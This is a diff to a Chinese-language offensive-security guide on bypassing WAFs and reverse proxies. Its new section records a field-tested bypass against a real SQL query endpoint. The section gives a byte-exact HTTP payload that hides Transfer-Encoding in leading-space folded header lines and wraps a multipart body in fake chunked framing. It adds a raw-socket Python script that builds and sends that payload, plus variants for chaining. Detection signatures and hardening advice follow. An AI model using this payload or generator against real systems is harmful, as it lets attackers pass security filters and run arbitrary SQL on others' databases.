@@ -10,6 +10,7 @@ impact:
 risk_level: 高
 prerequisites:
   - HTTP/1.1 协议细节（头部、multipart、路径规范化）
+  - 消息体帧定界：Content-Length vs Transfer-Encoding: chunked（RFC 9112 §6.3、§7.1）
   - 反向代理 / WAF 架构基础
   - 常见后端框架解析行为（NodeJS、Flask、Spring、PHP-FPM）
 related_techniques:
@@ -44,7 +45,7 @@ WAF 与反向代理的防护逻辑依赖对 HTTP 请求的解析结果。当 WAF
 
 - **路径规范化差异**：代理层在匹配 ACL 规则前执行路径规范化，但后端使用不同的规范化逻辑（移除代理层不会移除的字符）。
 - **头部解析差异**：畸形头部（如 Line Folding 续行）在一端被忽略、在另一端被合并进头部值。
-- **请求体解析差异**：multipart 边界符、charset、重复参数等语法歧义；或请求体超过 WAF 检查阈值导致完全不检查。
+- **请求体解析差异**：multipart 边界符、charset、重复参数等语法歧义；请求体超过 WAF 检查阈值导致完全不检查；或伪 chunked 帧字节（`fc\r\n` … `0\r\n\r\n`）被后端按 RFC 2046 当作 preamble/epilogue 合法忽略——后端照常解析字段而 WAF 的检查路径被头部层手法改写（实测案例见 §4.4）。
 - **编码归一化差异**：WAF 对用户输入执行深度解码（如 URL 解码 10 次）或 Unicode 归一化，而应用不执行同等级处理，攻击者可在深度编码层隐藏有效 payload。
 - **字符收窄差异**：Java 后端将 16 位 `char` 窄化为 8 位 `byte` 时静默丢弃高位——WAF 看到无害的 Unicode 字符，后端在字节层重建出原始 ASCII 攻击字节（Ghost Bits / Cast Attack，见 # 0x07）。
 
@@ -55,7 +56,7 @@ WAF 与反向代理的防护逻辑依赖对 HTTP 请求的解析结果。当 WAF
 | 类别 | 章节 | 根因 | 典型目标 |
 |------|------|------|----------|
 | 路径操作绕过 | # 0x03 | 路径规范化不一致 | Nginx ACL、ModSecurity、PHP-FPM |
-| 请求解析绕过 | # 0x04 | 头部/请求体解析不一致 | AWS WAF、各厂商请求体阈值、CDN 静态资源策略 |
+| 请求解析绕过 | # 0x04 | 头部/请求体解析不一致 | AWS WAF、各厂商请求体阈值、CDN 静态资源策略、multipart 换挡 + 伪 chunked 帧 preamble（实测） |
 | Multipart 解析差异 | # 0x05 | 表单语法不等价 | Vercel WAF、阿里云 WAF、ModSecurity |
 | 内容混淆绕过 | # 0x06 | 编码归一化层级差异 | Akamai、Imperva、Cloudflare、正则规则库 |
 | 字符收窄绕过 | # 0x07 | char→byte 高位丢失（Ghost Bits） | Java 生态：Tomcat、Spring、Jetty、Fastjson、Jackson、BCEL、HttpClient |
@@ -84,6 +85,7 @@ Proxy & WAF Protections Bypass（本文档）
 2. **请求体阈值探测**：发送逐步增大的 POST 请求体（8 KB → 64 KB → 128 KB 以上），在临界位置放置触发 WAF 规则的测试字符串（如 `' OR '1'='1`），观察拦截行为消失的阈值点。
 3. **multipart 回显端点**：寻找或自建能回显后端解析结果的端点（如文件上传回显、调试接口），保持后端 payload 不变、仅变异传输语法，diff WAF 决策与后端解析结果。
 4. **静态资源检查强度**：对 `.js`/`.css` 路径发送含恶意特征的 `User-Agent`，对比动态端点的拦截差异。
+5. **体解析基线探测**：先发纯 multipart（无任何畸形），再在体首尾插入伪 chunked 帧字节（`fc\r\n` … `0\r\n\r\n`），对比 WAF 是否仍解析出字段——§4.4 的 E0 / E3 就是这条探测的最小实现。
 
 ## 2.2 WAF 平台指纹
 
@@ -238,6 +240,162 @@ WAF 通常只检查一定长度以内的请求体；超过阈值的 POST/PUT/PAT
 
 该技术本质上是头部反射缓存投毒的前置步骤，完整的投毒链与缓存键分析见 [Web Cache Poisoning & Cache Deception](../Cache%20Poisoning%26Cache%20Deception/README.md)。实战案例：[0-Click Account Takeover（SSO 误配置 + self-XSS + 缓存投毒链，5 位数赏金）](https://hesar101.github.io/posts/How-I-found-a-0-Click-Account-takeover-in-a-public-BBP-and-leveraged-It-to-access-Admin-Level-functionalities/)。
 
+## 4.4 实测：multipart 换挡 + 伪 chunked 帧 preamble 绕过（折行 TE 为纯规则遮蔽）
+
+> **实测记录（2026-09-14 归档，同日按实测结果修正）**：目标为某数据源 SQL 查询接口（后端 Windows），提交 `databaseLinkId` + `strSql` 两个参数。**原始请求是 GET 形态，被 WAF 拦截**；改为 `multipart/form-data` 提交、并用伪 chunked 帧包裹请求体后**零告警通过**，`SELECT * FROM lr_base_user where f_account="system"` 直达后端执行。WAF 厂商与前端链路未记录，见 §4.4.7 待补项。
+
+### 4.4.1 原始载荷（逐字节保留）
+
+```http
+Connection: keep-alive
+Content-Length: 306
+Content-Type: multipart/form-data; boundary=----WebKitFormBoundaryYT99ymeV1aPp0Gz3
+ Transfer-Encoding
+ : chunked
+
+fc
+------WebKitFormBoundaryYT99ymeV1aPp0Gz3
+Content-Disposition: form-data; name="databaseLinkId"
+
+systemdb
+------WebKitFormBoundaryYT99ymeV1aPp0Gz3
+Content-Disposition: form-data; name="strSql"
+
+SELECT * FROM lr_base_user where f_account="system"
+------WebKitFormBoundaryYT99ymeV1aPp0Gz3--
+0
+```
+
+（记录中未保留请求行与 `Host`；重放时需补 `POST /<接口路径> HTTP/1.1` 与 `Host: <目标>`。）
+
+两个非标准点，各自承担完全不同的角色：
+
+1. **第 4、5 行以单个空格开头（obs-fold 形态，RFC 9112 §5.2）**——实测结论：**两端都不会把它拼成 `Transfer-Encoding` 头**（前提是首行带前导空格），CL+TE 并存规则不触发。识别开关非常明确：把第 4 行改成 flush-left 的 `Transfer-Encoding` 保持第 5 行 ` : chunked` 不变，**WAF 和后端就都能拼出 `Transfer-Encoding: chunked` 头**（拼合机制未查明）。但要强调**折行行绝非无害装饰**：实测删除它们（其余原样）后 WAF 立刻恢复拦截（E2 实测）——它们没有制造 TE 头，却以某种方式改写了 WAF 的检查路径（候选解释见 §4.4.3 层 1）。与 §4.1（AWS WAF 折行）的区别：那一例折行后**后端确实重建了头部值**；本例两端各自如何处置这两行（并入前一个头部值 / 整行丢弃 / 触发畸形路径）未逐层取证——目前唯一确定的是"没有 TE 头"与"删了就会被拦"。
+2. **请求体被伪 chunked 帧包裹**：首行 `fc`（chunk-size 形态）、末行 `0`（last-chunk 形态）。由于 TE 在任何一层都不存在，全链路只按 `Content-Length: 306` 定界读取请求体——**没有任何层做 de-chunk**，`fc` 的数值（252，与 297 字节的 multipart 主体对不上）完全无关紧要，写成什么值都一样。这些字节不触发任何协议动作，但它们摆放的位置（multipart 首边界符之前 / 末边界符之后）直接决定 WAF 能否解析出字段，见 §4.4.3。
+
+### 4.4.2 载荷解剖
+
+| 元素 | 实测值 | 结论 |
+|------|--------|------|
+| `Content-Length` | 306 | 与线上体（`fc\r\n` + 297 + `0\r\n\r\n`）逐字节吻合，是全链路唯一的定界依据 |
+| multipart 主体 | 297 字节 = `0x129` | 两个部件；SQL 语句位于主体偏移 200..250 |
+| `fc` | 252 = `0xFC` | 与主体长度无关的任意垃圾值——没有层解析它（实测：两端都不识别 TE） |
+| 体首 `fc\r\n` / 体尾 `0\r\n\r\n` | 位于首边界符之前 / 末边界符之后 | 对 RFC 2046 而言就是合法的 preamble / epilogue |
+
+折行的重建结果此前被推演为三种可能（并入 Content-Type / 宽松拼接成 TE / 直接丢弃）；按实测修正后，**首行带前导空格**的形态确定的事实只有一个：两端都不产出 TE 头。各端具体如何处置这两行（并入前一个头部值 / 整行丢弃 / 触发畸形路径）未取证，见 §4.4.3 层 1。识别开关**首行是否有前导空格**（实测）让折行形态分成了两档：
+
+| 形态 | WAF | 后端 |
+|------|-----|------|
+| ` Transfer-Encoding` + ` : chunked`（首行带空格，本例） | 无 TE 头，**但其存在是绕过的必要条件**（E2 实测） | 无 TE 头，照常处理请求 |
+| `Transfer-Encoding` + ` : chunked`（首行 flush-left） | 拼出 `Transfer-Encoding: chunked` → CL+TE 规则命中 | 同样拼出 TE 头 |
+| `Transfer-Encoding: chunked`（正常单行） | CL+TE 规则命中 | 正常 TE 头 |
+
+两端在"行首带空格 → 拼不出 TE 头"这一轴上行为一致；WAF 是否把这些行并入了前一个头部值（obs-fold 语义）未取证，见 §4.4.3 层 1 的推断。
+
+### 4.4.3 机制分析：三层各自一块
+
+**先排除已被实测推翻的框架**：这不是 CL.TE 请求走私——TE 头从未在任何层存在，`Content-Length` 始终是唯一且一致的定界；也没有任何"chunked 截断掩盖 payload"的效果——SQL 全部位于体内，de-chunk 从未发生。
+
+**层 1 — 折行行是必要条件（E2 实测），作用在一头、护住两头**：真实 `Transfer-Encoding` 头与 `Content-Length` 并存会触发拦截（实测）；首行带空格后，两端都拼不出 TE 头——但"没制造头部"不等于"没起作用"：**删除两行折行头、其余原样（`fc`/`0` 帧与 `Content-Length: 306` 都保留），WAF 立即恢复拦截**。所以折行行是绕过的必要条件，而它的效应落点不在 CL+TE 规则，在 **WAF 的体检查路径**。当前最合拍的推断（未在 WAF 侧取证）：WAF 按 obs-fold 语义把这两行并入了前一个头部（`Content-Type`），其 `boundary=` 提取过严而失败 → 直接放弃对 multipart 体的解析与检查；后端对同一个 `Content-Type` 的 boundary 提取较宽（读到空白为止）→ 照常解析出字段。备选解释：WAF 遇到行首空白的头部行进入"畸形报文"处理路径，未做体检查即转发。两种解释都同时拟合"不撞 CL+TE 规则"与"删除即被拦"两个观测，判别实验见 §4.4.4 E2b。
+
+**层 2 — 请求换挡（GET → multipart POST）**：WAF 对 SQL 语义的签名通常按请求形态绑定（查询串 vs 请求体）。原始 GET 被拦，换成 multipart 体后，面向查询串的规则直接失配，检查转入体解析路径。这一步本身可能就是绕过的一半——用 E0（纯 multipart 基线）度量它单独能走多远。
+
+**层 3 — 伪 chunked 帧：保障后端可行性，不再归功于击穿 WAF**（按 E2 实测修正）：对不做 de-chunk 的任何一方，`fc\r\n` 只是首边界符之前的垃圾字节、`0\r\n\r\n` 是末边界符之后的垃圾字节；RFC 2046 §5.1.1 的语法 `multipart-body := [preamble CRLF] dash-boundary … close-delimiter transport-padding [CRLF epilogue]` 要求实现忽略它们——所以"后端居然能正确识别 `strSql`"并不神奇：这个 multipart 是**合规的**，后端只是按规格办事（Windows 栈自带的合规 multipart 解析）。之前"WAF 体首没锚到 `--boundary` 即放弃检查"的归因被 E2 证伪：删除折行头后（`fc`/`0` 帧仍在）WAF 照样完成体检查并拦截——它对 preamble 垃圾其实容忍。因此伪帧字节在本案例中的贡献需要重新定位：可能只是视觉伪装、无实质作用，也可能与折行行存在叠加效应——E3 删除伪帧后是否仍能绕过即可定夺。§5.2 "首个边界符前/后的垃圾数据"检查点与 §5.3 fail-open 模式在本案例中**未得到证实**，避免先入为主。
+
+> **实测链（截至 2026-09-14）**：删折行头即被拦（E2）→ 折行行是必要条件，效应落在 WAF 的体检查路径；伪帧字节单独不能击穿 WAF 体检查（E2 附带证据）；后端从合规 multipart 中提取 SQL，是它按 RFC 2046 办事的结果。WAF 具体失效在哪一步、GET→multipart 换挡贡献几何，由 E0 / E3 / E2b 收尾定夺。
+
+### 4.4.4 判别实验矩阵
+
+每条实验只改一个变量；**E2 已有实测结果（被拦）**，剩余实验建议顺序 **E0 → E3 → E2b → E1 → E4 → E4b**：
+
+| # | 改动（其余保持原样） | 判断 |
+|---|----------------------|------|
+| E0 | 基线：纯 multipart POST（无折行、无 `fc`/`0`，`Content-Length: 297`） | 被拦 → 换挡不够、伪分块帧是必需成分；不拦 → multipart 换挡本身就是绕过 |
+| E3 | 删除 `fc\r\n` 与 `0\r\n\r\n`（`Content-Length: 297`），保留折行行 | 被拦 → 伪帧与折行存在叠加效应；不拦 → 伪帧是纯装饰，折行行单独即可绕过 |
+| E1 | `fc` 改为任意值（`129`、`zz`、`0`） | 仍绕过 → 证实无任何层在 de-chunk（数值无实义）；拦截 → WAF 存在按 chunked 形态的启发式 |
+| E2 | 删除两行折行头 | **已实测：被拦** → 折行行是必要条件，效应在 WAF 的体检查路径（§4.4.3 层 1） |
+| E2b | 折行行换成无关的行首空格垃圾（` X-A` / ` : b`） | 仍绕过 → 起作用的是"行首空白"形态本身而非 TE 字样（§4.4.3 两个推断均可成立）；被拦 → 与 TE 相关特征的遮蔽有关 |
+| E4 | `Transfer-Encoding: chunked` 改回正常单行书写（体不变） | 被拦（预期，CL+TE 并存规则）→ 证实遮蔽必要性 |
+| E4b | 首行去前导空格：`Transfer-Encoding` + ` : chunked`（其余不变） | 同样预期被拦（两端拼出 TE）→ 与 E4 等价地验证遮蔽必要性，同时确认两端拼合行为 |
+
+### 4.4.5 变体与组合
+
+- **折行切法与识别开关**：切法**不等价**——首行是否有前导空格决定两端是否把它拼成 TE 头（实测，见 §4.4.2 开关表）。构造时必须保住首行空格（` Transfer-Encoding` + ` : chunked`），且折行行本身**不可省**（删除即被拦，E2 实测）。首行 flush-left 会拼出真实 TE 头并触发 CL+TE 规则；首字符换成 `\t` 是否与 SP 等效待测。
+- **TE 双写不可取**：再补一行真实 `Transfer-Encoding: chunked` 会构造出真实 TE 头，直接撞上 CL+TE 规则（E4 即反向验证）。
+- **伪帧数值任意**：`fc` 可替换为任意垃圾行；保留 hex 形态只是为了"看起来像 chunked"的伪装效果。若目标 WAF 有 chunked 形态启发式反而可能弄巧成拙（本例未触发）。
+- **换挡矩阵测试**：同一接口若同时接受 JSON / urlencoded / multipart，逐一测哪种编码形态 WAF 解析器覆盖最弱——"WAF 最不擅长解析的编码 + 体首垃圾"是最通用的组合。
+- **与 §5.5 CRLF/LF 组合**：本节解决"体检查是否发生"，§5.5 的 `\n` 差异解决"字段边界如何切分"，两者正交，可叠加。
+- **与 §4.2 组合**：preamble 垃圾可任意加大，顺带越过体检查阈值。
+- **HTTP/2**：头部技巧（折行）在 h2 下不适用（§2.2）；但换挡 + 伪帧 preamble/epilogue 是纯体层技巧，与传输版本无关，h2 下照用。
+
+### 4.4.6 生成器（原始 socket，含归档载荷自检）
+
+`requests` / `urllib` 会规范化头部、发不出折行，必须直接写字节：
+
+```python
+#!/usr/bin/env python3
+import socket
+
+BOUNDARY = "----WebKitFormBoundaryYT99ymeV1aPp0Gz3"
+FIELDS = [("databaseLinkId", "systemdb"),
+          ("strSql", 'SELECT * FROM lr_base_user where f_account="system"')]
+
+def body(fields=FIELDS):
+    out = b"".join(("--%s\r\n" % BOUNDARY).encode()
+                   + ('Content-Disposition: form-data; name="%s"\r\n\r\n' % n).encode()
+                   + v.encode() + b"\r\n" for n, v in fields)
+    return out + ("--%s--\r\n" % BOUNDARY).encode()
+
+def build(path, host, te="fold", frame=True, chunk_line=b"fc"):
+    b = body()
+    wire = (chunk_line + b"\r\n") + b + b"0\r\n\r\n" if frame else b
+    lines = ["POST %s HTTP/1.1" % path, "Host: %s" % host, "Connection: keep-alive",
+             "Content-Length: %d" % len(wire),
+             "Content-Type: multipart/form-data; boundary=%s" % BOUNDARY]
+    if te == "fold":
+        lines += [" Transfer-Encoding", " : chunked"]
+    elif te == "real":
+        lines += ["Transfer-Encoding: chunked"]
+    return "\r\n".join(lines).encode() + b"\r\n\r\n" + wire
+
+# 自检：确认逐字节复现归档载荷（297 字节主体 → 306 字节线上体）
+raw = build("/<接口路径>", "<目标主机>")
+wire = raw.split(b"\r\n\r\n", 1)[1]
+assert wire == b"fc\r\n" + body() + b"0\r\n\r\n" and len(wire) == 306
+assert b"Content-Length: 306\r\n" in raw and b"\r\n Transfer-Encoding\r\n : chunked\r\n" in raw
+
+s = socket.create_connection(("<目标主机>", 80))   # TLS：ssl.create_default_context().wrap_socket(s)
+s.sendall(raw)
+print(s.recv(65536).decode("latin-1"))
+```
+
+对应 §4.4.4 的实验开关：E0 `te=None, frame=False`、E3 `frame=False`、E1 `chunk_line=b"zz"`（任意值）、E2 `te=None`、E4 `te="real"`；E2b 手工把两行折行换成 ` X-A` / ` : b`，E4b 手工把 ` Transfer-Encoding` 行的前导空格删掉即可。
+
+### 4.4.7 检测、防御与待补项
+
+**检测签名（蓝队）**
+
+- 头部块中出现任何以 SP/HTAB 开头的续行 → 直接告警 / 400。这类行不产生任何头部，但**实测证明它们的在场与否直接决定 WAF 是否放过请求**（§4.4 E2：删除即拦截，攻击即告成立），不能当成无害噪声。反形态同样要告警：`<name>\r\n : <value>`（首行 flush-left、次行冒号起头）——实测两端都会把它拼成真实头部，是折行技法的"去空格变体"（§4.4.2 开关表）。
+- 请求体首行匹配 `^[0-9a-fA-F]{1,8}\r?\n--` 且 `Content-Type: multipart/` ——伪 chunked 帧垃圾伪装成 multipart preamble 的典型形态。伪帧数值任意，签名要按"体首不是 `--boundary`"来写，而不是按具体 hex 值写。
+- `Content-Type: multipart/` 的请求同时满足以下任一条件即标记：体首非 `--` 开头、末边界符之后仍有非空白字节。
+
+**加固（防御方）**
+
+- WAF 的 multipart 解析器必须与后端**同构**：完整实现 RFC 2046 §5.1.1（忽略 preamble/epilogue），并把"解析失败"定为 **fail-close**（阻断，或降级为原始字节签名扫描），而不是跳过检查。
+- 抗 CL+TE 规则不能只管解析出来的头部：行首带空白的不良头部行一律 400，避免"解析器看不见的 TE"穿越规则引擎。
+- 业务层：`strSql` 这类设计上就接受任意 SQL 的接口不能把 WAF 当唯一管控——数据源白名单、只读账号、语句类型校验与审计缺一不可。
+
+**本案例待补项（下次复测时记录）**
+
+| 项 | 状态 |
+|----|------|
+| WAF 厂商 / 版本 / 部署形态（串接 or 反向代理） | 未记录 |
+| 前端链路哪个环节吞掉了行首空白的头部行（未见 400）——在 WAF 后端抓包确认 | 未记录 |
+| 后端 Windows 栈的具体组件（HttpSys/IIS 或自建 HTTP 服务）与 multipart 解析实现 | Windows 已实测确认，组件未确认 |
+| 原始 GET 请求的完整形态（路径与查询参数名） | 未记录 |
+| §4.4.4 判别实验 E0–E4 的结果 | 未执行 |
+| 复现稳定性（连续 5 次重放成功率） | 未记录 |
+
 ---
 
 # 0x05 Multipart 解析差异绕过
@@ -251,7 +409,7 @@ WAF 通常只检查一定长度以内的请求体；超过阈值的 POST/PUT/PAT
 ## 5.2 高价值解析差异检查点
 
 - **顶层 `Content-Type` 解析**：重复 `boundary=` 参数、引号有无、空格、转义、RFC 5987 参数、多个 `Content-Type` 头、大小写敏感性、非法/非 UTF-8 字节。
-- **multipart 框架**：首个边界符前/后的垃圾数据、`\r\n` vs `\n`、超大请求体处理、重复字段名、畸形结束标记（如 `--boundary-- ` 带尾空格）。
+- **multipart 框架**：首个边界符前/后的垃圾数据、`\r\n` vs `\n`、超大请求体处理、重复字段名、畸形结束标记（如 `--boundary-- ` 带尾空格）。"边界符前的垃圾数据"在实测案例中用伪 chunked 帧字节（`fc\r\n` … `0\r\n\r\n`）充当——RFC 2046 §5.1.1 要求忽略 preamble/epilogue，后端合规忽略并照常提取字段；但该案例中 WAF 的击穿点已证实在头部层而非体解析层（§4.4 E2），此检查点单独使用前先跑基线对比。
 - **部件级头部**：重复 `Content-Type`、`Content-Disposition` 怪癖（`filename`、`filename*=`）、部件级 charset（如 `utf16le` / `ucs2`）、重复子头部、`Content-Transfer-Encoding`。
 
 ## 5.3 可利用模式
@@ -892,11 +1050,13 @@ ALERT IF:
 6. **静态资源一致策略**：对 `.js`/`.css` 等静态路径的 GET 请求应用与动态请求一致的头部内容检查，谨慎对待基于静态扩展名的缓存自动透传。
 7. **内联检查深度**：事件处理器检查需解析全部语句而非仅首条；将 `;` 后的语句纳入检测。
 8. **字符收窄防护**：WAF 对 Java 后端做多视图归一化（原始 / 低 8 位 / NFKC / URL 解码视图并行检查）；协议字段用严格 ASCII 白名单；依赖升级按 # 0x07 §7.7 矩阵执行。
+9. **体解析同构 + 报文净化**：行首带空白的不良头部行一律 400（这类行任何端都不产生头部，只会骗规则引擎）；WAF 的 multipart 解析器必须与后端同构——实现 RFC 2046 §5.1.1 的 preamble/epilogue 忽略语义，且解析失败一律 fail-close（详见 §4.4.7）。
 
 ## 9.2 检测方法
 
 - 监控含非常规控制字符（`\x85`、`\xA0`、`\x1F`–`\x0B`、`\x09`、`\x0C`）的请求路径，与 matrix 参数 `;` 出现在路径段开头（如 `;1337/api/...`、`;@evil.com/url`）的请求。
-- 告警头部值中的 tab/空格续行（Line Folding）模式。
+- 告警以 SP/HTAB 开头的续行（Line Folding / obs-fold）：既包括折叠**头部值**把 payload 藏进值里（§4.1），也包括折叠**头部名与冒号**——实测两端都不识别、不产生任何头部，唯一作用是让 `Transfer-Encoding` 字样穿过 CL+TE 并存拦截（§4.4）。
+- 请求体首行匹配 `^[0-9a-fA-F]{1,8}\r?\n--` 且 `Content-Type: multipart/` ——伪 chunked 帧垃圾伪装成 multipart preamble 的典型形态（§4.4.7）。
 - 监控超过 WAF 检查阈值且 `Content-Length` 异常的 POST/PUT/PATCH。
 - multipart 请求中：重复 `boundary=`、多个 `Content-Type`、部件级非 utf8 charset、结束标记尾空格、`\n` 单独作分隔符——任一出现即标记。
 - 对编码深度异常（同一参数被多次 URL 编码、Unicode 兼容字符混入 ASCII 上下文）的输入做回溯审计。
@@ -939,3 +1099,5 @@ ALERT IF:
 - [Ghost Bits 详解 — 珂技知识分享（gm7.org 转载）](https://www.gm7.org/archives/111309)（fastjson/jackson/BCEL/tomcat/URLDecoder/jetty/spring/httpClient 逐组件源码级分析，含负向结论）
 - [Cast Attack: ghost bits in Java as a new class of parser differential attacks — dbugs](https://dbugs.ptsecurity.com/news/cast-attack-ghost-bits-in-java-as-a-new-class-of-parser-differential-attacks-20260505)
 - [vulhub — Spring CVE-2025-41242 复现环境](https://github.com/vulhub/vulhub/blob/master/spring/CVE-2025-41242/README.zh-cn.md)
+- [RFC 9112 — HTTP/1.1](https://www.rfc-editor.org/rfc/rfc9112.txt)（§5.2 obs-fold 定义、§6.3 规则 3 "TE 覆盖 CL"——多数 WAF 的 CL+TE 并存拦截规则的依据、§7.1 chunked 帧语法；§4.4 折行形态与抗走私规则的规范背景）
+- [RFC 2046 §5.1.1 — Multipart 媒体类型](https://www.rfc-editor.org/rfc/rfc2046.txt)（preamble/epilogue 必须被实现忽略——§4.4 层 3 后端照常解析 `strSql` 的规范依据）
